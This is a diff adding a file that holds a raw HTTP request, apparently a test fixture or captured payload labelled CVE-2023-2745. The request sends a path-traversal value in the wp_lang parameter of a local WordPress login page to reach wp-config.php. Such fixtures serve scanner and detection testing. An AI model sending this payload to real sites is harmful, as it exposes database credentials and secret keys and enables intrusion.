@@ -1,0 +1,7 @@
+GET /wp-login.php?wp_lang=../../../../../../../wp-config.php HTTP/1.1
+Host: 127.0.0.1:19043
+User-Agent: Mozilla/5.0 (Kubuntu; Linux i686) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/142.0.0.0 Safari/537.36
+Accept-Encoding: gzip
+
+
+[CVE-2023-2745]
